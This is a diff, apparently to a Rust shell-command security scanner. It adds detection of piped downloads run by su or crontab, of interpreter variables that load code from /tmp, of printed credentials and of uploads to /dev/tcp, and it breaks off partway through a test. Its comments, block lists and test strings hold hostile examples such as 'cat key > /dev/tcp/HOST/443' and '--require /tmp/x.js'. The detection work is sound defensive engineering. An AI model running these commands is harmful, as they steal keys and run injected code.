@@ -38,6 +38,7 @@ pub const INTERPRETERS: &[&str] = &[
     "elixir",
     "rscript",
     "pwsh",
+    "powershell",
     "iex",
     "invoke-expression",
     "cmd",
@@ -1665,15 +1666,18 @@ fn check_depth(
                 nested_inspect,
                 levels,
             );
-            if body.best_effort {
-                findings.extend(
-                    body_findings
-                        .into_iter()
-                        .filter(|finding| !crate::extract::is_incompleteness_finding(finding)),
-                );
-            } else {
-                findings.extend(body_findings);
+            // The upload check of this level reads `$(…)` and `sh -c`, but not a
+            // called function, a heredoc, backticks or `x=$(…)`. An upload it
+            // found already is not reported twice.
+            let known = findings.iter().any(is_upload_finding);
+            if !known && !body_findings.iter().any(is_upload_finding) {
+                let reroute = nested_inspect.may_reroute_uploads;
+                findings.extend(proven_uploads(&body.input, body.shell, depth + 1, reroute));
             }
+            findings.extend(body_findings.into_iter().filter(|finding| {
+                !(known && is_upload_finding(finding)
+                    || body.best_effort && crate::extract::is_incompleteness_finding(finding))
+            }));
         }
     }
 
@@ -4522,13 +4526,77 @@ fn current_shell_name(shell: ShellType) -> &'static str {
 /// fetch (`curl … | gunzip | source /dev/stdin`) or prints downloaded bytes
 /// (`echo "$(curl …)" | source /dev/stdin`). `None` when no stage of that
 /// pipeline downloads.
+/// The command word of a pipeline stage. In fish the words in front of it are
+/// commands themselves (`and curl URL | source`).
+fn stage_leader(stage: &tokenize::Segment, shell: ShellType) -> Option<&str> {
+    let mut words = stage.command.iter().chain(&stage.args);
+    if shell == ShellType::Fish {
+        words
+            .find(|word| {
+                !matches!(
+                    word.as_str(),
+                    "and" | "or" | "not" | "!" | "time" | "begin" | "if" | "while" | "else"
+                )
+            })
+            .map(String::as_str)
+    } else {
+        words.next().map(String::as_str)
+    }
+}
+
+/// A program that is no interpreter by name and runs what comes through the
+/// pipe all the same: `crontab -`, `at now`, `make -f -`, `su`, `pkexec sh`.
+fn pipe_sink_takes_orders(seg: &tokenize::Segment, shell: ShellType) -> Option<String> {
+    if !matches!(shell, ShellType::Posix | ShellType::Fish) {
+        return None;
+    }
+    let effective = resolve_effective_segment(seg, shell).ok()?;
+    let base = normalize_cmd_base(effective.command.as_deref()?, shell);
+    let args = argv_without_redirections(&effective.args, shell);
+    let words: Vec<String> = args
+        .iter()
+        .map(|arg| normalize_shell_token(arg, shell))
+        .collect();
+    let has = |names: &[&str]| words.iter().any(|word| names.contains(&word.as_str()));
+    let takes_orders = match base.as_str() {
+        "su" => !words.iter().any(|word| {
+            word.strip_prefix("--").map_or_else(
+                || word.starts_with('-') && word.contains(['c', 'h', 'V']),
+                |long| {
+                    ["command", "session-command", "help", "version"]
+                        .iter()
+                        .any(|name| long.starts_with(name))
+                },
+            )
+        }),
+        "osascript" => !has(&["-e"]) && (words.is_empty() || has(&["-"])),
+        "uv" => has(&["run"]) && has(&["-"]),
+        _ => super::shell_flow::takes_job(&base, &args, shell),
+    };
+    if takes_orders {
+        return Some(base);
+    }
+    crate::extract::launched_stdin_program(&base, &args, shell)
+}
+
 fn upstream_fetch_index(
     segments: &[tokenize::Segment],
     sink: usize,
     shell: ShellType,
 ) -> Option<usize> {
+    upstream_fetch_index_from(segments, 0, sink, shell)
+}
+
+/// [`upstream_fetch_index`] for a pipeline whose stages before `first` are
+/// known not to download.
+fn upstream_fetch_index_from(
+    segments: &[tokenize::Segment],
+    first: usize,
+    sink: usize,
+    shell: ShellType,
+) -> Option<usize> {
     let mut index = sink;
-    while index > 0
+    while index > first
         && matches!(
             segments[index].preceding_separator.as_deref(),
             Some("|" | "|&")
@@ -4536,9 +4604,7 @@ fn upstream_fetch_index(
     {
         index -= 1;
         let stage = &segments[index];
-        let is_fetch = stage
-            .command
-            .as_deref()
+        let is_fetch = stage_leader(stage, shell)
             .is_some_and(|command| is_url_fetch_command(&normalize_cmd_base(command, shell)));
         let prints_download = || {
             matches!(shell, ShellType::Posix | ShellType::Fish)
@@ -5032,9 +5098,17 @@ fn check_pipe_to_interpreter(
     findings: &mut Vec<Finding>,
 ) {
     let mut inspect_may_be_enabled = None;
+    // `curl URL | su | su | …`: one finding names the download, and no stage is
+    // searched for it twice.
+    let mut searched_to = 0usize;
+    let mut fetch_reported = false;
     for (i, seg) in segments.iter().enumerate() {
         if i == 0 {
             continue;
+        }
+        if !matches!(seg.preceding_separator.as_deref(), Some("|" | "|&")) {
+            searched_to = i;
+            fetch_reported = false;
         }
         if let Some(sep) = &seg.preceding_separator {
             if sep == "|" || sep == "|&" {
@@ -5044,11 +5118,21 @@ fn check_pipe_to_interpreter(
                 // pipeline counts; the finding names the fetch stage.
                 let (interpreter_opt, source_index) = match interpreter_opt {
                     Some(interpreter) => (Some(interpreter), i - 1),
-                    None if !exhausted && pipe_sink_sources_stdin(seg, shell) => {
-                        match upstream_fetch_index(segments, i, shell) {
-                            Some(fetch) => (Some(current_shell_name(shell).to_string()), fetch),
-                            None => (None, i - 1),
-                        }
+                    None if !exhausted && !fetch_reported => {
+                        let runs_input = if pipe_sink_sources_stdin(seg, shell) {
+                            Some(current_shell_name(shell).to_string())
+                        } else {
+                            pipe_sink_takes_orders(seg, shell)
+                        };
+                        runs_input
+                            .and_then(|name| {
+                                let fetch =
+                                    upstream_fetch_index_from(segments, searched_to, i, shell);
+                                searched_to = i;
+                                fetch_reported = fetch.is_some();
+                                Some((Some(name), fetch?))
+                            })
+                            .unwrap_or((None, i - 1))
                     }
                     None => (None, i - 1),
                 };
@@ -5799,6 +5883,134 @@ const SHELL_INJECTION_VARS: &[&str] = &["BASH_ENV", "ENV", "PROMPT_COMMAND"];
 /// Environment variables that hijack interpreter module/library search paths.
 const INTERPRETER_HIJACK_VARS: &[&str] = &["PYTHONPATH", "NODE_OPTIONS", "RUBYLIB", "PERL5LIB"];
 
+/// Node options that only change how it runs. All others may load a file.
+const HARMLESS_NODE_OPTIONS: &[&str] = &[
+    "--max-old-space-size",
+    "--max_old_space_size",
+    "--max-semi-space-size",
+    "--max-http-header-size",
+    "--openssl-legacy-provider",
+    "--no-deprecation",
+    "--no-warnings",
+    "--no-experimental-fetch",
+    "--no-experimental-strip-types",
+    "--no-network-family-autoselection",
+    "--trace-warnings",
+    "--trace-deprecation",
+    "--trace-uncaught",
+    "--throw-deprecation",
+    "--pending-deprecation",
+    "--unhandled-rejections",
+    "--enable-source-maps",
+    "--stack-trace-limit",
+    "--dns-result-order",
+    "--experimental-vm-modules",
+    "--experimental-strip-types",
+    "--experimental-specifier-resolution",
+    "--preserve-symlinks",
+    "--use-system-ca",
+    "--use-openssl-ca",
+    "--inspect",
+    "--inspect-brk",
+];
+
+/// Whether an interpreter variable adds no code from elsewhere: Node options
+/// that load nothing, or folders of the project the shell is in (`.`, `src`,
+/// `$PWD/lib`) in front of or behind the old value.
+fn loads_nothing_foreign(name: &str, value: &str) -> bool {
+    let mut value = value.replace(['"', '\''], "");
+    let is_plain = |text: &str| {
+        text.bytes()
+            .all(|byte| byte.is_ascii_alphanumeric() || matches!(byte, b'_' | b'.' | b'-'))
+    };
+    for old in [
+        format!("${{{name}:+:${{{name}}}}}"),
+        format!("${{{name}:+:${name}}}"),
+        format!("${{{name}:+${{{name}}}:}}"),
+        format!("${{{name}:+${name}:}}"),
+        format!("${{{name}:-}}"),
+        format!("${{{name}}}"),
+    ] {
+        value = value.replace(&old, "");
+    }
+    if name == "NODE_OPTIONS" {
+        return value
+            .split_whitespace()
+            .filter(|word| *word != "$NODE_OPTIONS")
+            .all(|word| {
+                let (option, setting) = word.split_once('=').unwrap_or((word, "0"));
+                HARMLESS_NODE_OPTIONS.contains(&option)
+                    // Node splits the value of a variable at its spaces.
+                    && is_plain(setting)
+                    // The debugger on a public address runs anyone's code.
+                    && (!option.starts_with("--inspect")
+                        || setting.bytes().all(|byte| byte.is_ascii_digit()))
+                    || word.bytes().all(|byte| byte.is_ascii_digit())
+            });
+    }
+    value.split(':').all(|folder| {
+        if folder == format!("${name}") {
+            return true;
+        }
+        let below = ["$PWD", "${PWD}", "$(pwd)", "`pwd`"]
+            .iter()
+            .find_map(|here| folder.strip_prefix(here))
+            .filter(|rest| rest.is_empty() || rest.starts_with('/'))
+            .map_or(folder, |rest| rest.strip_prefix('/').unwrap_or(rest));
+        !below.starts_with(['/', '~', '-'])
+            && !below.contains(['$', '`', '\\', '(', '{'])
+            && below.split('/').all(|part| part != "..")
+    })
+}
+
+/// A folder in which any user and program can put a file.
+fn names_shared_temporary_folder(name: &str, value: &str) -> bool {
+    let value = value.replace(['"', '\''], "");
+    value.split_whitespace().any(|word| {
+        // `--cpu-prof-dir=/tmp/profile`: Node only writes there.
+        let writes = name == "NODE_OPTIONS"
+            && word
+                .split_once('=')
+                .is_some_and(|(option, _)| WRITING_NODE_OPTIONS.contains(&option));
+        !writes
+            && ["/tmp/", "/var/tmp/", "/dev/shm/"].iter().any(|folder| {
+                word.match_indices(folder).any(|(at, _)| {
+                    let before = word[..at].strip_suffix("/private").unwrap_or(&word[..at]);
+                    // `-r/tmp/x.rb`
+                    let is_option = before.len() == 2 && before.starts_with('-');
+                    let is_inside = before
+                        .ends_with(|ch: char| ch.is_ascii_alphanumeric() || "_-./$}~".contains(ch))
+                        || before.ends_with("$(pwd)")
+                        || before.ends_with("`pwd`");
+                    is_option || !is_inside
+                })
+            })
+    })
+}
+
+/// Node options that name a file or folder Node writes to.
+const WRITING_NODE_OPTIONS: &[&str] = &[
+    "--cpu-prof-dir",
+    "--diagnostic-dir",
+    "--heap-prof-dir",
+    "--localstorage-file",
+    "--redirect-warnings",
+    "--report-dir",
+    "--report-directory",
+    "--trace-event-file-pattern",
+];
+
+/// Variables whose value makes the program behind them load a file first.
+const LOADING_VARS: &[&str] = &[
+    "PYTHONPATH",
+    "PYTHONSTARTUP",
+    "NODE_OPTIONS",
+    "RUBYLIB",
+    "RUBYOPT",
+    "PERL5LIB",
+    "PERL5OPT",
+];
+
 fn classify_env_var(
     name: &str,
     value: &str,
@@ -5819,7 +6031,7 @@ fn classify_env_var(
             "Shell injection environment variable",
             "can cause arbitrary script execution at shell startup",
         ))
-    } else if INTERPRETER_HIJACK_VARS.contains(&name) {
+    } else if INTERPRETER_HIJACK_VARS.contains(&name) && !loads_nothing_foreign(name, value) {
         Some((
             RuleId::InterpreterHijackEnv,
             Severity::High,
@@ -6047,11 +6259,17 @@ fn check_env_var_in_command(
     shell: ShellType,
     findings: &mut Vec<Finding>,
 ) {
+    // `cd /tmp/x; export PYTHONPATH=.`: the folder is not the project's.
+    let mut in_shared_folder = false;
+    let mut was_in_shared_folder = false;
     for segment in segments {
         // The tokenizer removes assignments before the command from argv.
         // Inspect each loader assignment, not the final environment map: a
         // later clear must not erase an earlier dangerous assignment.
-        if shell == ShellType::Posix && segment.raw.contains("LD_") {
+        let may_load = ["LD_", "BASH_ENV", "PYTHON", "NODE_OPTIONS", "RUBY", "PERL5"]
+            .iter()
+            .any(|name| segment.raw.contains(name));
+        if shell == ShellType::Posix && may_load {
             let (prefix, _, _) = tokenize::leading_env_assignments_bounded(
                 &segment.raw,
                 MAX_COMMAND_ANALYSIS_TOKENS_PER_SEGMENT,
@@ -6062,6 +6280,15 @@ fn check_env_var_in_command(
                     && !(name == "LD_LIBRARY_PATH" && literal_posix_word_equals(&value, ""))
                 {
                     emit_env_finding(&name, &value, findings);
+                } else if segment.command.is_some() && names_shared_temporary_folder(&name, &value)
+                {
+                    // `NODE_OPTIONS='--require /tmp/x.js' node app.js`. Other
+                    // folders are common here (`PYTHONPATH=/opt/app python3`).
+                    if name == "BASH_ENV" {
+                        emit_env_finding(&name, &value, findings);
+                    } else if LOADING_VARS.contains(&name.as_str()) {
+                        findings.push(foreign_code_env_finding(&name, &value));
+                    }
                 }
             }
         }
@@ -6070,11 +6297,43 @@ fn check_env_var_in_command(
         };
         let cmd_base = assignment_command_base(cmd, shell);
         match cmd_base.as_str() {
-            "export" => visit_export_assignments(
-                &segment.args,
-                shell,
-                &mut EnvWrapperSink::Findings(findings),
-            ),
+            "cd" | "chdir" | "pushd" | "popd" => {
+                let folder = segment
+                    .args
+                    .iter()
+                    .map(|arg| normalize_shell_token(arg, shell))
+                    .find(|arg| !matches!(arg.as_str(), "--" | "-P" | "-L" | "-e" | "-q"));
+                let next = match folder.as_deref() {
+                    _ if cmd_base == "popd" => was_in_shared_folder,
+                    None => cmd_base == "pushd" && was_in_shared_folder,
+                    Some("-") => was_in_shared_folder,
+                    Some(folder) => {
+                        names_shared_temporary_folder("", &format!("{folder}/"))
+                            // `cd /tmp; cd attacker`
+                            || in_shared_folder && !folder.starts_with(['/', '~', '$'])
+                    }
+                };
+                was_in_shared_folder = std::mem::replace(&mut in_shared_folder, next);
+            }
+            "export" => {
+                visit_export_assignments(
+                    &segment.args,
+                    shell,
+                    &mut EnvWrapperSink::Findings(findings),
+                );
+                for arg in segment.args.iter().filter(|_| in_shared_folder) {
+                    let word = normalize_shell_token(arg, shell);
+                    if let Some((name, value)) = word.split_once('=') {
+                        if INTERPRETER_HIJACK_VARS.contains(&name)
+                            && name != "NODE_OPTIONS"
+                            && !value.is_empty()
+                            && loads_nothing_foreign(name, value)
+                        {
+                            findings.push(foreign_code_env_finding(name, value));
+                        }
+                    }
+                }
+            }
             base if is_execution_wrapper(base, shell) => visit_wrapped_assignments(
                 segment,
                 base,
@@ -6102,6 +6361,25 @@ fn check_env_var_in_command(
             }
             _ => {}
         }
+    }
+}
+
+fn foreign_code_env_finding(name: &str, value: &str) -> Finding {
+    Finding {
+        rule_id: RuleId::InterpreterHijackEnv,
+        severity: Severity::High,
+        title: format!("Interpreter hijack environment variable: {name}"),
+        description: format!(
+            "{name} makes this program load code from a temporary folder that every program on this computer can write to"
+        ),
+        evidence: vec![Evidence::EnvVar {
+            name: name.to_string(),
+            value_preview: redact_env_value(value),
+        }],
+        human_view: None,
+        agent_view: None,
+        mitre_id: None,
+        custom_rule_id: None,
     }
 }
 
@@ -7646,6 +7924,10 @@ fn cidr_contains(host: &str, cidr: &str) -> Option<bool> {
     Some(net_bits == host_bits)
 }
 
+fn runs_pipe_input(seg: &tokenize::Segment, shell: ShellType) -> bool {
+    resolve_interpreter_name(seg, shell).is_some() || pipe_sink_sources_stdin(seg, shell)
+}
+
 fn check_base64_decode_execute(
     segments: &[tokenize::Segment],
     shell: ShellType,
@@ -7663,9 +7945,7 @@ fn check_base64_decode_execute(
                 if has_decode_flag {
                     if let Some(next_seg) = segments.get(i + 1) {
                         if let Some(ref sep) = next_seg.preceding_separator {
-                            if (sep == "|" || sep == "|&")
-                                && resolve_interpreter_name(next_seg, shell).is_some()
-                            {
+                            if (sep == "|" || sep == "|&") && runs_pipe_input(next_seg, shell) {
                                 findings.push(Finding {
                                     rule_id: RuleId::Base64DecodeExecute,
                                     severity: Severity::High,
@@ -7704,7 +7984,7 @@ fn check_base64_decode_execute(
                                 if let Some(next_seg) = segments.get(i + 1) {
                                     if let Some(ref next_sep) = next_seg.preceding_separator {
                                         if (next_sep == "|" || next_sep == "|&")
-                                            && resolve_interpreter_name(next_seg, shell).is_some()
+                                            && runs_pipe_input(next_seg, shell)
                                         {
                                             // A and A' see the same chain; fire once.
                                             let already_found = findings
@@ -12256,8 +12536,9 @@ enum UploadValueMode {
 /// is not an upload source, the same as `--user` and `--oauth2-bearer`
 /// (`UploadOptionValueKind::Wire`). What still counts: `@file` / `@-` (curl
 /// sends that file's lines as headers), and a command substitution that reads
-/// a sensitive file into the line (`X: $(cat ~/.ssh/id_rsa)`); a substitution
-/// tirith cannot evaluate stays incomplete, as before.
+/// a sensitive file into the line (`X: $(cat ~/.ssh/id_rsa)`). A substitution
+/// tirith cannot evaluate stays incomplete, except in a header that carries a
+/// login: `Authorization: Bearer $(gh auth token)` is the ordinary way too.
 ///
 /// curl reads a file only when the value STARTS with `@`, so a value whose
 /// first character comes from an expansion or substitution (`"$HDR"`,
@@ -12267,7 +12548,17 @@ enum UploadValueMode {
 /// treated as a header line.
 fn header_value_source(parsed: &ParsedShellWord) -> Result<Option<DataFlowSource>, ()> {
     if !parsed.complete {
-        return Err(());
+        // The words of fish and PowerShell are not taken apart: their text
+        // still holds the commands in it.
+        let text = parsed.literal.as_str();
+        let is_ordinary_login = parsed.dynamic_expansion
+            && !text.starts_with(['$', '(', '@'])
+            // The rest of `(gpg …)` may be in the next words.
+            && text.matches('(').count() == text.matches(')').count()
+            && is_login_header(text)
+            && !crate::sensitive_assets::tier1_sensitive_asset_candidate(text)
+            && !prints_secret_store(text);
+        return if is_ordinary_login { Ok(None) } else { Err(()) };
     }
     let first_is_dynamic = parsed.literal.starts_with('$')
         || parsed
@@ -12287,11 +12578,31 @@ fn header_value_source(parsed: &ParsedShellWord) -> Result<Option<DataFlowSource
             EvaluatedSubstitution::Literal(_) => {}
         }
     }
-    if incomplete {
+    let reads_secret_file = || {
+        parsed.substitutions.iter().any(|substitution| {
+            crate::sensitive_assets::tier1_sensitive_asset_candidate(&substitution.body)
+                || prints_secret_store(&substitution.body)
+        })
+    };
+    if incomplete && (!is_login_header(&parsed.literal) || reads_secret_file()) {
         Err(())
     } else {
         Ok(None)
     }
+}
+
+/// Whether a header line is one that logs in (`Authorization: …`,
+/// `PRIVATE-TOKEN: …`, `X-Api-Key: …`).
+///
+/// No header is meant for private keys or a whole keychain.
+fn is_login_header(line: &str) -> bool {
+    line.split_once(':').is_some_and(|(name, _)| {
+        let name = name.trim().to_ascii_lowercase();
+        name.ends_with("authorization")
+            || name.ends_with("token")
+            || name.ends_with("api-key")
+            || name.ends_with("apikey")
+    })
 }
 
 fn upload_value_source(
@@ -15782,6 +16093,271 @@ fn check_data_exfiltration(
     )
 }
 
+fn is_upload_finding(finding: &Finding) -> bool {
+    finding.rule_id == RuleId::DataExfiltration
+}
+
+/// The uploads of secrets a nested body proves on its own. What it leaves open
+/// is no finding here: the body may get its values from outside.
+fn proven_uploads(
+    input: &str,
+    shell: ShellType,
+    depth: usize,
+    environment_may_reroute: bool,
+) -> Vec<Finding> {
+    if !names_upload_tool(input) {
+        return Vec::new();
+    }
+    // `$HOME` stands for the home folder, whatever its name is.
+    let input = input.replace("${HOME}/", "~/").replace("$HOME/", "~/");
+    let (_, segments, _) = bounded_command_analysis_segments(&input, shell);
+    let mut findings = Vec::new();
+    let _public_ssh = PublicSshScope::enter(&segments);
+    check_data_exfiltration_depth(
+        &segments,
+        shell,
+        &mut findings,
+        FlowProof::Clean,
+        &mut StagedDataflow::default(),
+        depth,
+        environment_may_reroute,
+    );
+    findings.retain(is_upload_finding);
+    findings
+}
+
+/// Whether the text names a program that can send data away. Checked first, so
+/// an ordinary body costs one pass over its words.
+fn names_upload_tool(text: &str) -> bool {
+    text.split(|ch: char| !(ch.is_ascii_alphanumeric() || ch == '-'))
+        .any(|word| {
+            matches!(
+                word.to_ascii_lowercase().as_str(),
+                "curl"
+                    | "wget"
+                    | "http"
+                    | "https"
+                    | "xh"
+                    | "nc"
+                    | "ncat"
+                    | "netcat"
+                    | "socat"
+                    | "scp"
+                    | "rsync"
+                    | "rclone"
+                    | "dig"
+                    | "nslookup"
+                    | "resolve-dnsname"
+                    | "iwr"
+                    | "irm"
+                    | "invoke-webrequest"
+                    | "invoke-restmethod"
+                    | "tcp"
+                    | "udp"
+                    | "aws"
+                    | "gsutil"
+                    | "gcloud"
+                    | "gh"
+            )
+        })
+}
+
+/// Whether the command writes its output to another computer through bash's
+/// network files (`cat key > /dev/tcp/HOST/443`).
+fn writes_to_remote_socket(raw: &str, shell: ShellType) -> bool {
+    use super::shell_files::{simple_command, RedirectionKind};
+    raw.contains("/dev/")
+        && simple_command(raw, shell)
+            .redirections
+            .iter()
+            .filter(|item| {
+                matches!(
+                    item.kind,
+                    RedirectionKind::Write | RedirectionKind::ReadWrite
+                )
+            })
+            .any(|item| {
+                let target = normalize_shell_token(&item.target, shell);
+                ["/dev/tcp/", "/dev/udp/"].iter().any(|device| {
+                    target
+                        .strip_prefix(device)
+                        .and_then(|address| address.split_once('/'))
+                        .is_some_and(|(host, _)| socket_host_remote(host))
+                })
+            })
+}
+
+/// Whether a command inside a text prints private keys or a whole keychain.
+fn prints_secret_store(text: &str) -> bool {
+    static STORES: Lazy<Regex> = Lazy::new(|| {
+        Regex::new(
+            r"\bgpg2?\b[^|;&]*--export-secret-|\bsecurity\b[^|;&]*\b(?:dump-keychain|export)\b",
+        )
+        .expect("STORES")
+    });
+    STORES.is_match(text)
+}
+
+/// Whether a command prints a login token or a password (`gh auth token`).
+fn prints_credential(command: &str, args: &[String], shell: ShellType) -> bool {
+    if !matches!(
+        command,
+        "gh" | "gcloud" | "aws" | "az" | "security" | "op" | "kubectl" | "git" | "gpg" | "vault"
+    ) {
+        return false;
+    }
+    let words: Vec<String> = args
+        .iter()
+        .map(|arg| normalize_shell_token(arg, shell))
+        .collect();
+    let names: Vec<&str> = words
+        .iter()
+        .map(String::as_str)
+        .filter(|word| !word.starts_with('-'))
+        .collect();
+    let has = |options: &[&str]| words.iter().any(|word| options.contains(&word.as_str()));
+    // An option in front may bring its value: `aws --profile x configure …`.
+    let runs = |verbs: [&str; 2]| {
+        names
+            .iter()
+            .take(6)
+            .collect::<Vec<_>>()
+            .windows(2)
+            .any(|pair| pair == [&verbs[0], &verbs[1]])
+    };
+    match (command, names.as_slice()) {
+        ("gh", _) => runs(["auth", "token"]),
+        ("gcloud", ["auth", rest @ ..]) => rest
+            .iter()
+            .any(|word| matches!(*word, "print-access-token" | "print-identity-token")),
+        ("aws", _) => {
+            runs(["configure", "export-credentials"])
+                || runs(["sts", "get-session-token"])
+                || runs(["sts", "assume-role"])
+        }
+        ("az", _) => runs(["account", "get-access-token"]),
+        ("security", ["find-generic-password" | "find-internet-password", ..]) => {
+            words.iter().any(|word| {
+                word.starts_with('-') && !word.starts_with("--") && word.contains(['w', 'g'])
+            })
+        }
+        ("security", ["dump-keychain", ..]) => true,
+        ("op", ["read", ..]) => true,
+        ("kubectl", _) => runs(["config", "view"]) && has(&["--raw", "--raw=true"]),
+        ("git", ["credential", "fill", ..]) => true,
+        ("gpg", _) => words
+            .iter()
+            .any(|word| word.starts_with("--export-secret-")),
+        ("vault", ["read" | "print", ..]) => true,
+        _ => false,
+    }
+}
+
+fn segment_prints_credential(segment: &tokenize::Segment, shell: ShellType) -> bool {
+    resolve_effective_segment(segment, shell).is_ok_and(|effective| {
+        effective.command.as_deref().is_some_and(|command| {
+            prints_credential(&normalize_cmd_base(command, shell), &effective.args, shell)
+        })
+    })
+}
+
+/// Whether a word is where a web client takes a login: a header, `--user`, or
+/// the name in front of the host (`https://me:$(gh auth token)@github.com`).
+fn is_login_place(args: &[String], index: usize, shell: ShellType) -> bool {
+    const LONG: &[&str] = &[
+        "--auth",
+        "--header",
+        "--headers",
+        "--http-password",
+        "--oauth2-bearer",
+        "--pass",
+        "--password",
+        "--proxy-header",
+        "--proxy-user",
+        "--token",
+        "--user",
+    ];
+    let word = |at: usize| args.get(at).map(|arg| normalize_shell_token(arg, shell));
+    let names_login = |option: &str| {
+        matches!(option, "-H" | "-u" | "-U" | "-a")
+            || LONG.contains(&option.to_ascii_lowercase().as_str())
+            || shell == ShellType::PowerShell
+                && ["-headers", "-token"].contains(&option.to_ascii_lowercase().as_str())
+    };
+    let Some(own) = word(index) else {
+        return false;
+    };
+    let before = own.split(['$', '`']).next().unwrap_or_default();
+    let in_address = || {
+        before
+            .split_once("://")
+            .is_some_and(|(_, rest)| !rest.contains('/'))
+            && args[index].contains(")@")
+    };
+    own.split_once('=')
+        .is_some_and(|(option, _)| names_login(option))
+        || own.starts_with("-H")
+        || own.starts_with("-u")
+        || !before.contains("://") && is_login_header(before)
+        || in_address()
+        || index
+            .checked_sub(1)
+            .and_then(word)
+            .is_some_and(|option| names_login(&option))
+}
+
+/// `aws s3 cp FILE s3://…`, `gsutil cp`, `gcloud storage cp`, `gh gist create
+/// FILE`: only a copy of a file or an input that is known to be secret.
+fn analyze_cloud_copy_sink(
+    command: &str,
+    args: &[String],
+    shell: ShellType,
+    input: FlowProof,
+) -> ExtendedSinkProof {
+    let words: Vec<String> = args
+        .iter()
+        .map(|arg| normalize_shell_token(arg, shell))
+        .collect();
+    let mut names = words
+        .iter()
+        .map(String::as_str)
+        .filter(|word| *word == "-" || !word.starts_with('-'));
+    let (area, verbs): (Option<&str>, &[&str]) = match command {
+        "aws" => (Some("s3"), &["cp", "mv", "sync"]),
+        "gcloud" => (Some("storage"), &["cp", "mv", "rsync"]),
+        "gsutil" => (None, &["cp", "mv", "rsync"]),
+        "gh" => (Some("gist"), &["create"]),
+        _ => return ExtendedSinkProof::None,
+    };
+    if area.is_some_and(|area| !names.any(|word| word == area))
+        || !names.any(|word| verbs.contains(&word))
+    {
+        return ExtendedSinkProof::None;
+    }
+    let operands: Vec<&str> = names.collect();
+    let is_remote = |word: &str| word.starts_with("s3://") || word.starts_with("gs://");
+    let sources = match operands.iter().position(|word| is_remote(word)) {
+        _ if command == "gh" => operands.as_slice(),
+        Some(target) => &operands[..target],
+        None => return ExtendedSinkProof::None,
+    };
+    let takes_input = sources.contains(&"-") || (command == "gh" && sources.is_empty());
+    let source = if let Some(path) = sources.iter().find(|path| sensitive_operand(path)) {
+        (DataFlowSource::SensitiveFile, Some(path.to_string()))
+    } else if takes_input && input == FlowProof::Sensitive {
+        (DataFlowSource::PipedSensitiveFile, None)
+    } else {
+        return ExtendedSinkProof::None;
+    };
+    ExtendedSinkProof::Remote {
+        sink: DataFlowSink::RemoteCopy,
+        operation: DataFlowOperation::Copy,
+        consumes_stdin: false,
+        direct_source: Some(source.0),
+        direct_path: source.1,
+    }
+}
+
 fn check_data_exfiltration_depth(
     segments: &[tokenize::Segment],
     shell: ShellType,
@@ -16208,6 +16784,16 @@ fn check_data_exfiltration_depth(
                         replacement_stdout = merge_flow_proof(replacement_stdout, child_stdout);
                         replacement_stderr = merge_flow_proof(replacement_stderr, child_stderr);
                     }
+                    // `curl -H "Authorization: Bearer $(gh auth token)"` is how
+                    // a token is meant to be used.
+                    ExecutableRelation::ArgumentValue { index }
+                        if child_segments.len() == 1
+                            && segment_prints_credential(
+                                &child_segments[0],
+                                occurrence.body.shell,
+                            )
+                            && !prints_secret_store(&occurrence.body.input)
+                            && is_login_place(&effective.args, index, shell) => {}
                     ExecutableRelation::ArgumentValue { index } => {
                         argument_flows
                             .entry(index)
@@ -16253,6 +16839,7 @@ fn check_data_exfiltration_depth(
         let mut current_read = if has_replacement {
             replacement_stdout
         } else if environment_dump
+            || prints_credential(&cmd_base, &effective.args, shell)
             || (sensitive_stdin_redirection
                 && (is_shell_dataflow_reader(&cmd_base, shell)
                     || crate::env_guard::is_data_preserving_transform(&cmd_base)))
@@ -16422,6 +17009,9 @@ fn check_data_exfiltration_depth(
             }
             "scp" | "rsync" => analyze_remote_copy_sink(&cmd_base, &effective.args, shell),
             "rclone" => analyze_rclone_sink(&effective.args, shell),
+            "aws" | "gsutil" | "gcloud" | "gh" => {
+                analyze_cloud_copy_sink(&cmd_base, &effective.args, shell, upload_input_flow)
+            }
             // `nc host port < .env`: the redirection feeds stdin (see
             // `routing`) and is not part of the client's own argv.
             "nc" | "ncat" | "netcat" => analyze_netcat_sink(
@@ -16563,6 +17153,19 @@ fn check_data_exfiltration_depth(
             }
             FlowProof::Clean => FlowProof::Clean,
         };
+        if produced_flow == FlowProof::Sensitive && writes_to_remote_socket(&seg.raw, shell) {
+            findings.push(classified_data_exfiltration_finding(
+                DataFlowSink::RawSocket,
+                DataFlowOperation::SocketSend,
+                if pipe_connected {
+                    piped_source
+                } else if environment_dump {
+                    DataFlowSource::SensitiveEnvironmentReference
+                } else {
+                    DataFlowSource::SensitiveFile
+                },
+            ));
+        }
         update_staged_lineage(staged, seg, &cmd_base, shell, produced_flow);
         let produced_stderr = if has_replacement {
             replacement_stderr
@@ -23841,6 +24444,57 @@ mod tests {
             ShellType::Posix,
             RuleId::DataExfiltration,
         ));
+    }
+
+    #[test]
+    fn interpreter_variables_are_judged_by_what_they_load() {
+        let hijack = |command: &str| {
+            check_default(command, ShellType::Posix)
+                .iter()
+                .any(|finding| {
+                    matches!(
+                        finding.rule_id,
+                        RuleId::InterpreterHijackEnv | RuleId::ShellInjectionEnv
+                    )
+                })
+        };
+        for command in [
+            "export NODE_OPTIONS=--max-old-space-size=4096",
+            "export NODE_OPTIONS=\"--max-old-space-size=4096 --openssl-legacy-provider\"",
+            "export NODE_OPTIONS=\"$NODE_OPTIONS --max-old-space-size 8192\"",
+            "export NODE_OPTIONS=\"\"",
+            "export NODE_OPTIONS=--inspect=9230",
+            "export PYTHONPATH=",
+            "export PYTHONPATH=.",
+            "export PYTHONPATH=src:tests",
+            "export PYTHONPATH=\"$PWD/src:$PYTHONPATH\"",
+            "export PYTHONPATH=\"$(pwd)${PYTHONPATH:+:$PYTHONPATH}\"",
+            "NODE_OPTIONS='--require dotenv/config' node app.js",
+            "PYTHONPATH=/opt/app python3 main.py",
+            "PYTHONPATH=tests/tmp/x python3 main.py",
+        ] {
+            assert!(!hijack(command), "{command}");
+        }
+        for command in [
+            "export NODE_OPTIONS='--require /evil/hook.js'",
+            "export NODE_OPTIONS=\"--max-old-space-size=4096 -r ./x.js\"",
+            "export NODE_OPTIONS=--import=./x.mjs",
+            "export NODE_OPTIONS=--inspect=0.0.0.0:9229",
+            "export NODE_OPTIONS=$X",
+            "export PYTHONPATH=/evil/modules",
+            "export PYTHONPATH=../evil",
+            "export PYTHONPATH=$PWD/../evil",
+            "export PYTHONPATH=.:$X",
+            "export PYTHONPATH=~/.x",
+            "NODE_OPTIONS='--require /tmp/x.js' node app.js",
+            "NODE_OPTIONS=--import=/tmp/x.mjs node app.js",
+            "PYTHONPATH=/tmp/x python3 app.py",
